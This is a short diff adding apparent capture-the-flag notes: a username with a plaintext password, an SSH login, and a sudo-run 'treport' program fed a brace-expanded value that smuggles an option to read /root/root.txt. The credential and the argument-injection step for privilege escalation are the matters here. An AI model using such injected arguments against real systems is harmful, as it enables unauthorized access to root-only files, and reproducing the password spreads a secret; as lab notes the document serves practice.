@@ -1,0 +1,7 @@
+user: code
+pass: B3stC0d3r2021@@!
+--> ssh
+
+$ sudo /usr/bin/treport
+>3
+>{-K,/root/root.txt}
